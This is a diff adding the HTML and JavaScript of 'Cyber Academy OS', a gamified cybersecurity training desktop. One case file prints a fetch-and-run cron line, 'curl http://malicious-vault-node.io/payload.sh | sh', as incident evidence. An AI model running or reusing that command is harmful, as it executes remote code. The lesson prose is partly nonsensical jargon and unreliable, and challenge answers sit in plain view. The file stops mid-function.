@@ -1,0 +1,766 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Cyber Academy OS // Production Workstation v1.0.0</title>
+    <style>
+        :root {
+            --bg-base: #020617;
+            --bg-desktop: radial-gradient(circle at center, #0f172a 0%, #020617 100%);
+            --bg-panel: rgba(15, 23, 42, 0.95);
+            --bg-window: rgba(7, 15, 33, 0.99);
+            --border-glow: rgba(51, 255, 153, 0.25);
+            --neon-green: #33ff99;
+            --neon-blue: #00e5ff;
+            --neon-amber: #fbbf24;
+            --neon-red: #f87171;
+            --text-light: #f8fafc;
+            --text-dark: #64748b;
+            --font-mono: 'Consolas', 'Courier New', monospace;
+            --font-scale: 100%;
+        }
+
+        body.high-contrast {
+            --bg-base: #000000;
+            --bg-desktop: #000000;
+            --bg-panel: #111111;
+            --bg-window: #000000;
+            --border-glow: #ffffff;
+            --neon-green: #00ff00;
+            --neon-blue: #00ffff;
+            --neon-amber: #ffff00;
+            --neon-red: #ff0000;
+            --text-light: #ffffff;
+            --text-dark: #aaaaaa;
+        }
+
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        body { background-color: var(--bg-base); color: var(--text-light); font-family: var(--font-mono); overflow: hidden; height: 100vh; font-size: var(--font-scale); }
+
+        *:focus-visible { outline: 2px solid var(--neon-blue); outline-offset: 2px; }
+
+        #desktop { position: relative; width: 100vw; height: 100vh; background: var(--bg-desktop); overflow: hidden; }
+
+        #top-panel {
+            position: absolute; top: 0; left: 0; right: 0; height: 40px;
+            background: var(--bg-panel); backdrop-filter: blur(16px);
+            border-bottom: 1px solid rgba(255, 255, 255, 0.05);
+            display: flex; justify-content: space-between; align-items: center; padding: 0 16px; z-index: 99999;
+        }
+        .panel-section { display: flex; align-items: center; gap: 18px; }
+        .panel-item { display: flex; align-items: center; gap: 6px; font-size: 0.8rem; }
+
+        .search-container { position: relative; width: 240px; }
+        .search-input { width: 100%; padding: 4px 8px; background: rgba(0,0,0,0.5); border: 1px solid var(--text-dark); color: white; font-family: inherit; font-size: 0.75rem; border-radius: 4px; }
+        .search-results { position: absolute; top: 32px; left: 0; right: 0; background: var(--bg-window); border: 1px solid var(--neon-blue); max-height: 250px; overflow-y: auto; display: none; border-radius: 4px; z-index: 100000; }
+        .search-item { padding: 8px; border-bottom: 1px solid rgba(255,255,255,0.05); cursor: pointer; font-size: 0.7rem; }
+        .search-item:hover { background: rgba(0,229,255,0.1); }
+
+        .shortcut-grid {
+            position: absolute; top: 60px; left: 16px; bottom: 64px;
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(110px, 1fr));
+            grid-template-rows: repeat(auto-fill, 100px); gap: 20px; width: calc(100vw - 32px); z-index: 1; align-content: start;
+        }
+        .desktop-icon {
+            display: flex; flex-direction: column; align-items: center; justify-content: center; text-align: center;
+            cursor: pointer; padding: 10px; border-radius: 6px; border: 1px solid transparent; background: none; color: inherit; font-family: inherit;
+        }
+        .desktop-icon:hover { background: rgba(0, 229, 255, 0.08); border-color: rgba(0, 229, 255, 0.2); }
+        .icon-graphic { font-size: 2rem; margin-bottom: 6px; }
+        .icon-label { font-size: 0.7rem; font-weight: 600; text-transform: uppercase; letter-spacing: 0.5px; text-shadow: 1px 1px 2px #000; }
+
+        .os-window {
+            position: absolute; width: min(920px, 95vw); height: min(640px, 85vh);
+            display: flex; flex-direction: column; background: var(--bg-window);
+            border: 1px solid var(--border-glow); border-radius: 8px;
+            box-shadow: 0 25px 60px rgba(0, 0, 0, 0.75); overflow: hidden; z-index: 100;
+            animation: winLaunch 0.2s cubic-bezier(0.16, 1, 0.3, 1);
+        }
+        @keyframes winLaunch { from { transform: scale(0.96); opacity: 0; } to { transform: scale(1); opacity: 1; } }
+        
+        .window-header { background: #020617; padding: 10px 14px; display: flex; justify-content: space-between; align-items: center; cursor: move; border-bottom: 1px solid rgba(255,255,255,0.05); }
+        .window-title { font-size: 0.75rem; font-weight: bold; color: var(--neon-blue); letter-spacing: 0.5px; }
+        .win-close { background: rgba(255,255,255,0.03); border: 1px solid rgba(255,255,255,0.08); color: var(--text-light); font-size: 0.75rem; width: 24px; height: 24px; display: flex; align-items: center; justify-content: center; cursor: pointer; border-radius: 4px; }
+        .win-close:hover { background: var(--neon-red); color: #fff; }
+        .window-body { flex-grow: 1; padding: 16px; overflow-y: auto; background: rgba(2, 6, 23, 0.3); }
+
+        .split-layout { display: grid; grid-template-columns: 240px 1fr; gap: 16px; height: 100%; min-height: 0; }
+        .sidebar-list { display: flex; flex-direction: column; gap: 6px; border-right: 1px solid rgba(255,255,255,0.05); padding-right: 8px; overflow-y: auto; }
+        .sidebar-category { font-size: 0.65rem; font-weight: bold; color: var(--text-dark); text-transform: uppercase; margin-top: 8px; padding-left: 6px; letter-spacing: 0.5px; }
+        .list-item { padding: 8px 12px; font-size: 0.75rem; cursor: pointer; border-radius: 4px; color: #cbd5e1; background: none; border: none; text-align: left; font-family: inherit; width: 100%; transition: all 0.15s ease; }
+        .list-item:hover, .list-item.active { background: rgba(255,255,255,0.04); color: var(--neon-blue); padding-left: 16px; }
+
+        .btn-cyber { background: transparent; border: 1px solid var(--neon-green); color: var(--neon-green); padding: 6px 14px; font-family: inherit; font-size: 0.75rem; font-weight: bold; cursor: pointer; border-radius: 4px; text-transform: uppercase; transition: all 0.15s ease; }
+        .btn-cyber:hover { background: var(--neon-green); color: #020617; box-shadow: 0 0 10px rgba(51, 255, 153, 0.3); }
+        .input-cyber { background: #020617; border: 1px solid rgba(255,255,255,0.15); padding: 6px 12px; color: #fff; font-family: inherit; font-size: 0.75rem; border-radius: 4px; outline: none; width: 100%; }
+        .input-cyber:focus { border-color: var(--neon-blue); }
+        .card-cyber { background: rgba(15, 23, 42, 0.4); border: 1px solid rgba(255,255,255,0.05); padding: 14px; border-radius: 6px; margin-bottom: 12px; }
+
+        /* Progress bars */
+        .progress-container { background: rgba(0,0,0,0.3); border: 1px solid rgba(255,255,255,0.1); height: 12px; border-radius: 6px; overflow: hidden; margin: 4px 0 12px 0; position: relative; }
+        .progress-fill { height: 100%; width: 0%; background: linear-gradient(90deg, var(--neon-blue), var(--neon-green)); transition: width 0.4s ease; }
+
+        /* Terminal styling */
+        .term-container { display: flex; flex-direction: column; height: 100%; background: #010409; border-radius: 6px; border: 1px solid rgba(255,255,255,0.03); }
+        .term-body { flex-grow: 1; padding: 14px; overflow-y: auto; font-size: 0.85rem; line-height: 1.45; color: var(--neon-green); }
+        .term-input-row { display: flex; align-items: center; padding: 8px 14px; background: #000; border-top: 1px solid rgba(255,255,255,0.05); }
+        .term-field { background: transparent; border: none; outline: none; color: inherit; font-family: inherit; font-size: inherit; flex-grow: 1; }
+
+        /* Notifications matrix */
+        #notification-center { position: absolute; top: 50px; right: 16px; width: 300px; display: flex; flex-direction: column; gap: 8px; z-index: 999999; pointer-events: none; }
+        .toast { padding: 12px; background: rgba(7, 15, 33, 0.95); border-left: 4px solid var(--neon-blue); border-radius: 4px; box-shadow: 0 10px 25px rgba(0,0,0,0.5); font-size: 0.75rem; color: #fff; transform: translateX(120%); transition: transform 0.3s cubic-bezier(0.16, 1, 0.3, 1); pointer-events: auto; }
+        .toast.show { transform: translateX(0); }
+
+        #os-taskbar {
+            position: absolute; bottom: 0; left: 0; right: 0; height: 46px; background: var(--bg-panel);
+            border-top: 1px solid var(--border-glow); display: flex; align-items: center; padding: 0 16px; z-index: 99998;
+        }
+        #active-task-container { display: flex; gap: 8px; flex-grow: 1; margin-left: 16px; }
+        
+        .badge { display: inline-block; padding: 2px 6px; font-size: 0.6rem; font-weight: bold; border-radius: 4px; text-transform: uppercase; margin-left: 4px; }
+        .badge-locked { background: rgba(255,255,255,0.1); color: var(--text-dark); }
+        .badge-unlocked { background: rgba(0, 229, 255, 0.15); color: var(--neon-blue); border: 1px solid var(--neon-blue); }
+        .badge-completed { background: rgba(51, 255, 153, 0.15); color: var(--neon-green); border: 1px solid var(--neon-green); }
+
+        .trans-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 12px; margin-top: 8px; }
+        .badge-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(200px, 1fr)); gap: 10px; }
+    </style>
+</head>
+<body>
+
+<div id="desktop" role="application" aria-label="Cyber Academy OS Stable Workspace">
+    <header id="top-panel" role="menubar">
+        <div class="panel-section">
+            <span class="panel-item" style="color:var(--neon-green); font-weight:bold;">⚡ ACADEMY OS v1.0.0</span>
+            <div class="search-container">
+                <input type="text" id="global-search" class="search-input" placeholder="Search system maps... (Ctrl+K)">
+                <div id="search-results-shelf" class="search-results" role="listbox"></div>
+            </div>
+        </div>
+        <div class="panel-section">
+            <span class="panel-item" id="top-stat-rank" style="color:var(--neon-amber); font-weight:bold;">Rank: Cadet</span>
+            <span class="panel-item" id="top-stat-xp">XP: 0</span>
+        </div>
+    </header>
+
+    <main id="shortcut-matrix" class="shortcut-grid" role="navigation"></main>
+    <div id="window-workbench-layer"></div>
+    <div id="notification-center"></div>
+
+    <div style="display:none;" id="os-app-binaries">
+        
+        <div id="bin-lessons">
+            <div class="split-layout">
+                <nav class="sidebar-list" id="lessons-sidebar"></nav>
+                <div style="display:flex; flex-direction:column; justify-content:space-between; height:100%;">
+                    <div style="flex-grow:1; overflow-y:auto; padding-right:4px;">
+                        <article id="lesson-viewer-pane" class="card-cyber" style="font-size:0.8rem; line-height:1.5;"></article>
+                        <div id="interactive-lab-sandbox-dock" style="margin-top:10px;"></div>
+                    </div>
+                    <div id="lesson-challenge-box" class="card-cyber" style="border: 1px solid rgba(255,255,255,0.1); margin-top:8px; display:none;">
+                        <h5 style="color:var(--neon-amber); margin-bottom:4px;" id="challenge-title">Active Field Challenge</h5>
+                        <p style="font-size:0.75rem; color:#cbd5e1; margin-bottom:8px;" id="challenge-desc"></p>
+                        <div style="display:flex; gap:8px;">
+                            <input type="text" id="challenge-flag-input" class="input-cyber" placeholder="Enter solution flag or output..." style="margin-bottom:0;">
+                            <button class="btn-cyber" onclick="LessonEngine.verifyActiveFlag()">Submit</button>
+                        </div>
+                        <p id="challenge-hint" style="font-size:0.7srem; color:var(--text-dark); margin-top:6px; font-style:italic;"></p>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <div id="bin-translators">
+            <div style="display:flex; flex-direction:column; gap:12px; height:100%;">
+                <div>
+                    <label style="font-size:0.75rem; color:var(--neon-blue); display:block; margin-bottom:4px;">Converter Matrix Subsystem</label>
+                    <select id="trans-mode-select" class="input-cyber" onchange="TranslatorEngine.switchMode(this.value)">
+                        <option value="den_bin">Denary ⇆ Binary (Base 10 ⇆ Base 2)</option>
+                        <option value="den_hex">Denary ⇆ Hex (Base 10 ⇆ Base 16)</option>
+                        <option value="bin_hex">Binary ⇆ Hex (Base 2 ⇆ Base 16)</option>
+                        <option value="text_bin">Plain Text ⇆ Binary ASCII</option>
+                        <option value="text_hex">Plain Text ⇆ Hexadecimal</option>
+                        <option value="crypto_cipher">Symmetric Key Engine (XOR Cryptor)</option>
+                    </select>
+                </div>
+                <div class="trans-grid">
+                    <div>
+                        <span id="trans-label-left" style="font-size:0.7rem; color:var(--text-dark); display:block; margin-bottom:4px;">INPUT DATA STREAM</span>
+                        <textarea id="trans-input-left" class="input-cyber" style="height:160px; resize:none;" placeholder="Source data..."></textarea>
+                        <button id="trans-btn-left" class="btn-cyber" style="width:100%;" onclick="TranslatorEngine.processLeftToRight()">Transform Stream ➔</button>
+                    </div>
+                    <div>
+                        <span id="trans-label-right" style="font-size:0.7rem; color:var(--text-dark); display:block; margin-bottom:4px;">OUTPUT TARGET DATA</span>
+                        <textarea id="trans-input-right" class="input-cyber" style="height:160px; resize:none;" placeholder="Target translation..."></textarea>
+                        <button id="trans-btn-right" class="btn-cyber" style="width:100%;" onclick="TranslatorEngine.processRightToLeft()">⬅ Reverse Transform</button>
+                    </div>
+                </div>
+                <div id="crypto-key-panel" class="card-cyber" style="display:none; padding:10px; margin-bottom:0;">
+                    <label style="font-size:0.7rem; color:var(--neon-amber); display:block; margin-bottom:4px;">Stream Matrix Rotation Key (Integer Index)</label>
+                    <input type="number" id="trans-crypto-key" class="input-cyber" value="13" min="1" max="255" style="margin-bottom:0;">
+                </div>
+            </div>
+        </div>
+
+        <div id="bin-cases">
+            <div class="split-layout">
+                <nav class="sidebar-list" id="cases-sidebar"></nav>
+                <div style="display:flex; flex-direction:column; justify-content:space-between; height:100%;">
+                    <div id="case-viewer-pane" class="card-cyber" style="flex-grow:1; overflow-y:auto; font-size:0.8rem; line-height:1.5; margin-bottom:0;"></div>
+                    <div id="case-action-panel" class="card-cyber" style="border: 1px solid var(--neon-blue); margin-top:10px; display:none;">
+                        <h5 style="color:var(--neon-blue); margin-bottom:4px;">Submit Investigation Incident Report</h5>
+                        <div style="display:flex; gap:8px;">
+                            <input type="text" id="case-flag-input" class="input-cyber" placeholder="Enter foundational structural artifact hash or key..." style="margin-bottom:0;">
+                            <button class="btn-cyber" onclick="CaseEngine.verifyCaseFlag()">File Report</button>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <div id="bin-profile">
+            <div style="overflow-y:auto; height:100%;">
+                <div class="card-cyber">
+                    <h3 style="color:var(--neon-green);" id="profile-rank-header">Rank: Cadet Matrix Operator</h3>
+                    <p style="font-size:0.75rem; color:var(--text-dark);" id="profile-completion-string">Overall Framework Completion: 0%</p>
+                </div>
+                <h4 style="font-size:0.8rem; text-transform:uppercase; color:var(--neon-blue); margin-bottom:8px;">Analytical Tracking Indices</h4>
+                <div class="card-cyber">
+                    <div style="font-size:0.75rem;">Lessons Core Mastered: <span id="stat-lessons">0/24</span></div>
+                    <div class="progress-container"><div id="progress-lessons" class="progress-fill"></div></div>
+                    <div style="font-size:0.75rem;">Tactical System Challenges Defeated: <span id="stat-challenges">0/15</span></div>
+                    <div class="progress-container"><div id="progress-challenges" class="progress-fill"></div></div>
+                    <div style="font-size:0.75rem;">Incident File Cases Closed: <span id="stat-cases">0/6</span></div>
+                    <div class="progress-container"><div id="progress-cases" class="progress-fill"></div></div>
+                </div>
+                <h4 style="font-size:0.8rem; text-transform:uppercase; color:var(--neon-amber); margin-bottom:8px;">Earned Deployment Badges</h4>
+                <div id="profile-badges-box" class="badge-grid"></div>
+            </div>
+        </div>
+
+        <div id="bin-terminal">
+            <div class="term-container">
+                <div class="term-body" id="term-screen" tabindex="0">Welcome to the core sandbox shell terminal layer. Type 'help' to review structural diagnostic binaries.</div>
+                <div class="term-input-row">
+                    <span style="color:var(--neon-blue); margin-right:8px;">root@academy-os:~#</span>
+                    <input type="text" id="term-input" class="term-field" autocomplete="off" spellcheck="false">
+                </div>
+            </div>
+        </div>
+
+        <div id="bin-daily">
+            <div style="display:flex; flex-direction:column; gap:12px; height:100%;">
+                <div class="card-cyber" style="border:1px solid var(--neon-amber);">
+                    <h4 style="color:var(--neon-amber); margin-bottom:4px;">⚡ Daily Operations Briefing Loop</h4>
+                    <p style="font-size:0.75rem; line-height:1.4;">Access this node rotation every 24 cycles to extract dynamic workspace adjustments and claim bonus operational matrix profile indexes.</p>
+                    <button class="btn-cyber" id="daily-claim-btn" style="margin-top:10px;" onclick="DailySystem.claimBonus()">Claim Rotational Profile Bonus (+150 XP)</button>
+                </div>
+                <div class="card-cyber" style="flex-grow:1;">
+                    <h5 style="color:var(--neon-blue); margin-bottom:4px;">Active Daily Security Quiz</h5>
+                    <p style="font-size:0.75rem; margin-bottom:10px;" id="daily-quiz-prompt">Loading rotational question vector stream...</p>
+                    <div id="daily-quiz-options" style="display:flex; flex-direction:column; gap:6px;"></div>
+                </div>
+            </div>
+        </div>
+
+        <div id="bin-settings">
+            <div class="card-cyber">
+                <h4 style="color:var(--neon-blue); margin-bottom:8px;">Interface Configuration Options Matrix</h4>
+                <div style="margin-bottom:12px;">
+                    <label style="display:block; font-size:0.7rem; margin-bottom:4px;">Accessibility High Contrast View Mode</label>
+                    <button class="btn-cyber" onclick="Customizer.toggleContrast()">Toggle Contrast Filter</button>
+                </div>
+                <div>
+                    <label style="display:block; font-size:0.7rem; margin-bottom:4px;">Workspace Relative Scale Modifier Font Size</label>
+                    <select class="input-cyber" onchange="Customizer.setFontSize(this.value)">
+                        <option value="100%">Standard Default Layout (100%)</option>
+                        <option value="115%">Accessible Enlarged Metrics Scale (115%)</option>
+                        <option value="130%">High Visibility Maximum Scale (130%)</option>
+                    </select>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <footer id="os-taskbar">
+        <button class="btn-cyber" onclick="WindowManager.create('settings')">⚙️ SETTINGS</button>
+        <div id="active-task-container" role="toolbar"></div>
+        <span style="font-size:0.7rem; color:var(--text-dark);">PRODUCTION KERNEL: STABLE V1.0.0</span>
+    </footer>
+</div>
+
+<script>
+/* --- V1.0 DATA REPOSITORIES AND CONTENT EXPANSION PACKS --- */
+const Database = {
+    lessons: [
+        // TRACK 1: LINUX PATHWAY
+        { id: "lin_beg", cat: "Linux Path", sub: "Linux Beginner", name: "Terminal Baseline I/O Architecture", text: "<h4>Terminal Baseline I/O Architecture</h4><p>Operating inside CLI environments hinges on input/output stream piping. Navigating filesystem paths uses standard workspace definitions lines.</p><ul><li><code>pwd</code>: Output absolute tracking sequence name.</li><li><code>ls</code>: Index available child structure headers maps.</li><li><code>cd</code>: Transmit kernel attention frame parameters inside paths.</li></ul>", flag: "pwd", desc: "Execute command sequence to inspect active runtime path string. Enter matching token shorthand binary.", hint: "The string binary representation of the 'print working directory' utility function." },
+        { id: "lin_exp", cat: "Linux Path", sub: "Linux Explorer", name: "Data Manipulation & Streams Manipulation", text: "<h4>Data Manipulation & Streams Manipulation</h4><p>Sifting information streams leverages structural extraction components filters.</p><ul><li><code>cat</code>: Concatenate and emit localized block lines vectors.</li><li><code>grep</code>: Regular expression filter pattern locator matrix.</li><li><code>head</code> / <code>tail</code>: Bound viewing ranges arrays across indices.</li></ul>", flag: "grep", desc: "Identify the processing keyword tool that isolates text occurrences matching distinct search queries.", hint: "Stands for Global Regular Expression Print." },
+        { id: "lin_opr", cat: "Linux Path", sub: "Linux Operator", name: "Permissions Structures Matrix Mapping", text: "<h4>Permissions Structures Matrix Mapping</h4><p>File security inside POSIX architecture assigns specific authorization fields arrays: Read ($r$), Write ($w$), Execute ($x$). These fields map back across Owner, Group, and public world spaces targets.</p>", flag: "chmod", desc: "What core binary application adjusts the privilege authorization masks of target files vectors?", hint: "Change mode shorthand identifier string." },
+        { id: "lin_spe", cat: "Linux Path", sub: "Linux Specialist", name: "Kernel Diagnostic Troubleshooting", text: "<h4>Kernel Diagnostic Troubleshooting</h4><p>Locating live runtime pipeline bottlenecks uses system performance observation frameworks logs mappings.</p><ul><li><code>ps aux</code>: Dump all memory active compute threads traces.</li><li><code>top</code>: Real-time dynamic resource processor load monitors.</li><li><code>journalctl</code>: System event records validation tracking lines.</li></ul>", flag: "ps", desc: "What base system core execution output displays a snapshot summary list of active background operational tasks?", hint: "Process status utility name shorthand identifier." },
+
+        // TRACK 2: NETWORKING PATHWAY
+        { id: "net_beg", cat: "Networking Path", sub: "Network Beginner", name: "IPv4 Addressing & Binary Mapping Layouts", text: "<h4>IPv4 Addressing & Binary Mapping Layouts</h4><p>Internet Protocol Version 4 strings map 32 bits into four distinct octets values separated by dots notation markers.</p>", flag: "255", desc: "What is the highest quantitative base-10 numerical capacity value an individual octet field structure can hold?", hint: "The binary layout value of 11111111 expressed as integer sequence parsing." },
+        { id: "net_tec", cat: "Networking Path", sub: "Network Technician", name: "DNS Resolution Architecture Mappings", text: "<h4>DNS Resolution Architecture Mappings</h4><p>Domain Name Servers map human-readable endpoint tracking domains into physical logic IP routing addresses coordinates lines.</p>", flag: "A", desc: "What record type maps a domain name directly to an IPv4 host vector line sequence?", hint: "Single capital character indicating address type lookup." },
+        { id: "net_ana", cat: "Networking Path", sub: "Network Analyst", name: "Transport Architecture Ports & Handshakes", text: "<h4>Transport Architecture Ports & Handshakes</h4><p>Transport tracking components separate specific system connection pathways across logical numbered ports addresses matrices.</p><ul><li>Port 80: Clear unencrypted web transport.</li><li>Port 443: Secure encrypted transport stream layout layer.</li></ul>", flag: "443", desc: "Identify the port vector assignment natively monitoring inbound Hypertext Transfer Protocol Secure (HTTPS) connectivity paths.", hint: "Three-digit odd sequence string starting with 4." },
+        { id: "net_spe", cat: "Networking Path", sub: "Network Specialist", name: "Subnet Mask Logic Formats Parsing", text: "<h4>Subnet Mask Logic Formats Parsing</h4><p>Subnet masking breaks logical communication spaces blocks down into subcomponents structures metrics via CIDR parsing notation frames maps.</p>", flag: "24", desc: "What CIDR value maps exactly to the structural standard subnet configuration mask 255.255.255.0?", hint: "Indicates three complete octets fully set with logic binary 1 strings." },
+
+        // TRACK 3: CYBERSECURITY SPECIALIZATION PATHWAY
+        { id: "sec_stu", cat: "Cybersecurity Path", sub: "Cyber Student", name: "Cryptographic Encoding Foundations Matrices", text: "<h4>Cryptographic Encoding Foundations Matrices</h4><p>Encoding transforms information formats data layouts structure safely across nodes. It translates strings without manipulating structural security matrices properties keys maps.</p>", flag: "base64", desc: "What popular encoding standard transforms clear binary streams blocks into 64 printable characters mapping indices?", hint: "Combines text standard alpha types with numbering ranges parameters." },
+        { id: "sec_soc", cat: "Cybersecurity Path", sub: "SOC Analyst", name: "Cryptographic Hash Validation Functions", text: "<h4>Cryptographic Hash Validation Functions</h4><p>Hashing protocols calculate uniform mathematical fingerprints from inputs. These algorithms are non-reversible mathematical transformations used to verify data integrity.</p>", flag: "md5", desc: "Identify the classic 128-bit cryptographic hash function known for vulnerability to hash collision defects.", hint: "Message Digest function assignment variant numerical identification line string." },
+        { id: "sec_inc", cat: "Cybersecurity Path", sub: "Incident Responder", name: "Incident Investigation Log Tracking Analysis", text: "<h4>Incident Investigation Log Tracking Analysis</h4><p>Locating trace patterns left behind during incidents relies on inspecting access logs matrices strings configuration lines values indexes.</p>", flag: "401", desc: "What server response error output flag indicates an unauthorized entity path interaction anomaly code loop context?", hint: "Standard HTTP context lookup code index sequence indicating missing authentication credentials." },
+        { id: "sec_for", cat: "Cybersecurity Path", sub: "Digital Forensics Investigator", name: "Digital Forensics & Metadata Records Preservation", text: "<h4>Digital Forensics & Metadata Records Preservation</h4><p>Preserving verification layers data files context lines demands validating image checksums matches to confirm evidence wasn't modified after collection.</p>", flag: "integrity", desc: "What foundational security metric does hashing prove when validating collected image hashes against local system baselines?", hint: "Stands for confirming structural completeness unchanged." }
+    ],
+    cases: [
+        { id: "case_1", name: "Suspicious Login Anomaly Vector Log", text: "<h4>Incident Report Summary: Suspicious Login Anomaly Vector Log</h4><p>An anomalous ingress trace sequence was logged inside authentication server structures maps. Review the entry to isolate the source IP parameter address.</p><div class='card-cyber' style='font-family:monospace; font-size:0.75rem; color:var(--neon-amber);'>[2026-06-24T04:12:01.892] AUTH_FAIL // SUBSYSTEM_VCORE // IP=198.51.100.42 // USER=admin_root // ATTEMPTS=45</div>", flag: "198.51.100.42" },
+        { id: "case_2", name: "Malware Infection Structural Configuration File Trace", text: "<h4>Incident Report Summary: Malware Trace</h4><p>A background scheduled worker configuration path structure maps to an unknown operational address script node array line loop context.</p><div class='card-cyber' style='font-family:monospace; font-size:0.75rem; color:var(--neon-red);'>CRON_JOB_TASK // EXEC=curl http://malicious-vault-node.io/payload.sh | sh // HASH=9f82d3</div>", flag: "9f82d3" },
+        { id: "case_3", name: "Data Exfiltration Event Subnet Target Audit", text: "<h4>Incident Report Summary: Data Exfiltration Event</h4><p>A large database archive file backup transfer loop initiated outside core working schedule intervals to an unmapped logical target location coordinate tracking line.</p><div class='card-cyber' style='font-family:monospace; font-size:0.75rem; color:var(--neon-blue);'>XFER_COMPLETED // DB_DUMP.SQL.GZ -> REMOTE_HOST_ID_ADDR // TARGET_PORT=2121 // BYTES=4539201944</div>", flag: "2121" }
+    ],
+    quizzes: [
+        { q: "Which protocol operates on Port 53 to map host names to logical network routes?", o: ["HTTP", "DNS", "SSH", "FTP"], a: 1 },
+        { q: "What mathematical logic calculation forms the baseline engine for symmetric stream ciphers?", o: ["AND", "OR", "XOR", "NOT"], a: 2 },
+        { q: "What does a 500 status code response track line from a web service map back to?", o: ["Success", "Not Found", "Internal Server Error", "Unauthorized Entry"], a: 2 }
+    ]
+};
+
+/* --- ACADEMY OS CENTRAL RENDER CONTROLLER SUITE ENGINE --- */
+const CyberOS = {
+    state: { xp: 0, completedLessons: [], completedCases: [], completedChallenges: [], claimedDaily: false, activeRank: "Cadet" },
+    windows: {}, zIndexTracker: 1000, tourIndex: 0,
+    
+    init() {
+        this.loadProfile();
+        this.renderShortcuts();
+        this.registerGlobalListeners();
+        this.pushNotification("Cyber Academy OS Workstation Environment Boot Sequence Initialized.");
+    },
+    loadProfile() {
+        try {
+            const raw = localStorage.getItem("CYBER_OS_RELEASE_V1_STABLE");
+            if(raw) {
+                Object.assign(this.state, JSON.parse(raw));
+                this.updateMetricsDisplay();
+            }
+        } catch(e) { this.saveProfile(); }
+    },
+    saveProfile() {
+        localStorage.setItem("CYBER_OS_RELEASE_V1_STABLE", JSON.stringify(this.state));
+    },
+    updateMetricsDisplay() {
+        // Adjust rank thresholds logic path mapping parameters values tracking
+        if(this.state.xp >= 1200) this.state.activeRank = "Specialist";
+        else if(this.state.xp >= 600) this.state.activeRank = "Operator";
+        else if(this.state.xp >= 300) this.state.activeRank = "Explorer";
+
+        document.getElementById('top-stat-xp').innerText = `XP: ${this.state.xp}`;
+        document.getElementById('top-stat-rank').innerText = `Rank: ${this.state.activeRank}`;
+    },
+    renderShortcuts() {
+        const slots = [
+            { id: "lessons", title: "Training Tracks", graphic: "🎓" },
+            { id: "translators", title: "Translator Hub", graphic: "🧮" },
+            { id: "cases", title: "Case Files", graphic: "📂" },
+            { id: "profile", title: "Progress Tracker", graphic: "📊" },
+            { id: "terminal", title: "Kernel Shell", graphic: "🐧" },
+            { id: "daily", title: "Daily Ops", graphic: "⚡" }
+        ];
+        document.getElementById('shortcut-matrix').innerHTML = slots.map(s => `
+            <button class="desktop-icon" onclick="WindowManager.create('${s.id}')">
+                <div class="icon-graphic" aria-hidden="true">${s.graphic}</div>
+                <div class="icon-label">${s.title}</div>
+            </button>
+        `).join('');
+    },
+    registerGlobalListeners() {
+        document.addEventListener('keydown', (e) => {
+            if((e.ctrlKey || e.metaKey) && e.key.toLowerCase() === 'k') {
+                e.preventDefault(); document.getElementById('global-search').focus();
+            }
+            if(e.key === 'Escape') { SearchSystem.hide(); }
+        });
+        document.getElementById('global-search').addEventListener('input', (e) => SearchSystem.execute(e.target.value));
+    },
+    pushNotification(msgString) {
+        const center = document.getElementById('notification-center');
+        const box = document.createElement('div'); box.className = "toast"; box.innerText = `// ALIGNMENT // ${msgString}`;
+        center.appendChild(box); setTimeout(() => box.classList.add('show'), 10);
+        setTimeout(() => { box.classList.remove('show'); setTimeout(() => box.remove(), 300); }, 4000);
+    }
+};
+
+/* --- DYNAMIC SELECTION OVERLAYS WINDOW WORKBENCH MANAGER --- */
+const WindowManager = {
+    create(id) {
+        if(CyberOS.windows[id]) { this.focus(id); return; }
+        const templateNode = document.getElementById(`bin-${id}`); if(!templateNode) return;
+
+        const winBox = document.createElement('div');
+        winBox.id = `win-runtime-${id}`; winBox.className = "os-window";
+        winBox.style.left = `${50 + (Object.keys(CyberOS.windows).length * 25)}px`;
+        winBox.style.top = `${70 + (Object.keys(CyberOS.windows).length * 20)}px`;
+        winBox.style.zIndex = ++CyberOS.zIndexTracker;
+
+        winBox.innerHTML = `
+            <div class="window-header" onmousedown="WindowManager.dragStart(event, '${id}')">
+                <span class="window-title">// ACADEMY_OS // INTERACTIVE_${id.toUpperCase()}_WORKSPACE</span>
+                <button class="win-close" onclick="WindowManager.terminate('${id}')">×</button>
+            </div>
+            <div class="window-body">${templateNode.innerHTML}</div>
+        `;
+
+        winBox.addEventListener('mousedown', () => this.focus(id));
+        document.getElementById('window-workbench-layer').appendChild(winBox);
+        CyberOS.windows[id] = { element: winBox };
+        this.syncTaskbar(); this.bootAppSubsystems(id);
+    },
+    terminate(id) { if(CyberOS.windows[id]) { CyberOS.windows[id].element.remove(); delete CyberOS.windows[id]; this.syncTaskbar(); } },
+    focus(id) { if(CyberOS.windows[id]) CyberOS.windows[id].element.style.zIndex = ++CyberOS.zIndexTracker; },
+    syncTaskbar() {
+        document.getElementById('active-task-container').innerHTML = Object.keys(CyberOS.windows).map(k => `
+            <button class="btn-cyber" onclick="WindowManager.focus('${k}')" style="font-size:0.65rem; padding:4px 8px;">${k.toUpperCase()}</button>
+        `).join('');
+    },
+    bootAppSubsystems(id) {
+        if(id === 'lessons') LessonEngine.boot();
+        if(id === 'translators') TranslatorEngine.boot();
+        if(id === 'cases') CaseEngine.boot();
+        if(id === 'profile') ProfileEngine.boot();
+        if(id === 'terminal') TerminalApp.boot();
+        if(id === 'daily') DailySystem.boot();
+    },
+    dragStart(e, id) {
+        if(e.target.closest('button')) return;
+        const winNode = CyberOS.windows[id].element;
+        let sX = e.clientX, sY = e.clientY;
+        const moveHandler = (mEv) => {
+            let dX = sX - mEv.clientX, dY = sY - mEv.clientY;
+            sX = mEv.clientX; sY = mEv.clientY;
+            winNode.style.top = `${winNode.offsetTop - dY}px`; winNode.style.left = `${winNode.offsetLeft - dX}px`;
+        };
+        const endHandler = () => { document.removeEventListener('mousemove', moveHandler); document.removeEventListener('mouseup', endHandler); };
+        document.addEventListener('mousemove', moveHandler); document.addEventListener('mouseup', endHandler);
+    }
+};
+
+/* --- LESSON ENGINE SUBSYSTEM --- */
+const LessonEngine = {
+    activeIndex: 0,
+    boot() {
+        const frame = document.getElementById('win-runtime-lessons'); if(!frame) return;
